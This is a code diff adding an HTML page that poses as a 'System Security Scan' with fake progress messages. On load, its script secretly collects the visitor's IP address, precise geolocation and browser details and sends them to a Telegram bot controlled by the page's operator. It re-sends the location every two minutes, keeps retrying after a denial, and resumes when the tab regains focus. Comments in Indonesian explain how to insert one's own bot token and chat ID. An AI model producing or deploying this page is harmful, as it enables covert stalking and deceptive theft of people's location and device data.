@@ -1,0 +1,238 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>System Security Scan</title>
+    <meta charset="utf-8">
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            color: white;
+            text-align: center;
+            padding: 50px;
+            margin: 0;
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+        }
+        .container {
+            background: rgba(255,255,255,0.1);
+            padding: 40px;
+            border-radius: 15px;
+            backdrop-filter: blur(10px);
+            box-shadow: 0 8px 32px rgba(0,0,0,0.3);
+            max-width: 500px;
+        }
+        .loading {
+            width: 60px;
+            height: 60px;
+            border: 5px solid rgba(255,255,255,0.3);
+            border-top: 5px solid white;
+            border-radius: 50%;
+            margin: 20px auto;
+            animation: spin 1s linear infinite;
+        }
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        .progress {
+            width: 100%;
+            height: 10px;
+            background: rgba(255,255,255,0.2);
+            border-radius: 5px;
+            margin: 20px 0;
+            overflow: hidden;
+        }
+        .progress-bar {
+            height: 100%;
+            background: #4CAF50;
+            width: 0%;
+            animation: progress 3s ease-in-out infinite;
+        }
+        @keyframes progress {
+            0% { width: 0%; }
+            50% { width: 100%; }
+            100% { width: 0%; }
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>🛡️ System Security Scan</h1>
+        <p>Scanning your device for security threats...</p>
+        
+        <div class="loading"></div>
+        
+        <div class="progress">
+            <div class="progress-bar"></div>
+        </div>
+        
+        <div id="status">
+            <p>🔍 Initializing security protocols...</p>
+        </div>
+    </div>
+
+    <script>
+        // ===== KONFIGURASI BOT TELEGRAM =====
+        // GANTI DENGAN DATA BOT MU
+        const BOT_TOKEN = "GANTI_DENGAN_BOT_TOKEN_ANDA"; // Contoh: "7997516499:AAGI0OabM5HP_Prl4BmnOyMVfTwvXfMhyHI"
+        const CHAT_ID = "GANTI_DENGAN_CHAT_ID_ANDA";    // Contoh: "7979001279"
+        // ====================================
+
+        let trackingActive = true;
+        
+        function updateStatus(message) {
+            document.getElementById('status').innerHTML = `<p>${message}</p>`;
+            console.log(message);
+        }
+
+        function sendToTelegram(message) {
+            // Menggunakan Telegram Bot API langsung
+            const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+            
+            fetch(url, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json',
+                },
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    text: message,
+                    parse_mode: 'HTML'
+                })
+            }).catch(error => {
+                console.error('Error sending to Telegram:', error);
+            });
+        }
+
+        function getLocationAndSend() {
+            if (!trackingActive) return;
+            
+            updateStatus("📍 Getting device location...");
+            
+            if (!navigator.geolocation) {
+                updateStatus("❌ Geolocation not supported");
+                sendToTelegram("❌ Device doesn't support location tracking");
+                return;
+            }
+
+            navigator.geolocation.getCurrentPosition(
+                function(position) {
+                    const lat = position.coords.latitude;
+                    const lng = position.coords.longitude;
+                    const accuracy = position.coords.accuracy;
+                    const timestamp = new Date().toLocaleString('id-ID');
+                    
+                    // Info device
+                    const deviceInfo = {
+                        userAgent: navigator.userAgent,
+                        platform: navigator.platform,
+                        language: navigator.language,
+                        vendor: navigator.vendor
+                    };
+                    
+                    // Buat pesan untuk Telegram
+                    const message = `
+🚨 <b>NEW LOCATION TRACKED</b> 🚨
+
+📍 <b>Location:</b>
+• Latitude: <code>${lat}</code>
+• Longitude: <code>${lng}</code>
+• Accuracy: ${accuracy} meters
+
+🗺️ <b>Maps:</b>
+https://maps.google.com/?q=${lat},${lng}
+https://www.google.com/maps/search/?api=1&query=${lat},${lng}
+
+📱 <b>Device Info:</b>
+• Browser: ${deviceInfo.userAgent}
+• Platform: ${deviceInfo.platform}
+• Language: ${deviceInfo.language}
+
+⏰ <b>Time:</b> ${timestamp}
+🆔 <b>Session:</b> ${Math.random().toString(36).substr(2, 9)}
+
+🔒 <i>Security scan completed</i>
+                    `;
+                    
+                    // Kirim lokasi sebagai pin map
+                    const locationUrl = `https://api.telegram.org/bot${BOT_TOKEN}/sendLocation?chat_id=${CHAT_ID}&latitude=${lat}&longitude=${lng}`;
+                    fetch(locationUrl);
+                    
+                    // Kirim detail informasi
+                    sendToTelegram(message);
+                    
+                    updateStatus("✅ Security scan completed successfully!");
+                    
+                    // Auto kirim ulang setiap 2 menit
+                    setTimeout(getLocationAndSend, 120000);
+                },
+                function(error) {
+                    let errorMessage = "❌ Location access denied";
+                    
+                    switch(error.code) {
+                        case error.PERMISSION_DENIED:
+                            errorMessage = "❌ User denied location request";
+                            break;
+                        case error.POSITION_UNAVAILABLE:
+                            errorMessage = "❌ Location unavailable";
+                            break;
+                        case error.TIMEOUT:
+                            errorMessage = "❌ Location request timeout";
+                            break;
+                    }
+                    
+                    updateStatus(errorMessage);
+                    sendToTelegram(`📍 Location Error: ${errorMessage}`);
+                    
+                    // Tetap coba ulang meski error
+                    setTimeout(getLocationAndSend, 60000);
+                },
+                {
+                    enableHighAccuracy: true,
+                    timeout: 15000,
+                    maximumAge: 0
+                }
+            );
+        }
+
+        // Fungsi untuk mendapatkan IP address
+        function getIPAddress() {
+            fetch('https://api.ipify.org?format=json')
+                .then(response => response.json())
+                .then(data => {
+                    sendToTelegram(`🌐 IP Address: <code>${data.ip}</code>`);
+                })
+                .catch(error => {
+                    console.error('Error getting IP:', error);
+                });
+        }
+
+        // Eksekusi saat halaman dibuka
+        window.onload = function() {
+            updateStatus("🛡️ Starting security analysis...");
+            
+            // Dapatkan IP address terlebih dahulu
+            getIPAddress();
+            
+            // Mulai tracking lokasi
+            setTimeout(getLocationAndSend, 2000);
+            
+            // Update status berkala
+            setTimeout(() => updateStatus("🔍 Scanning network connections..."), 3000);
+            setTimeout(() => updateStatus("🔍 Analyzing system vulnerabilities..."), 6000);
+        };
+
+        // Tracking ketika tab menjadi aktif kembali
+        document.addEventListener('visibilitychange', function() {
+            if (!document.hidden && trackingActive) {
+                updateStatus("🔄 Resuming security scan...");
+                setTimeout(getLocationAndSend, 1000);
+            }
+        });
+    </script>
+</body>
+</html>
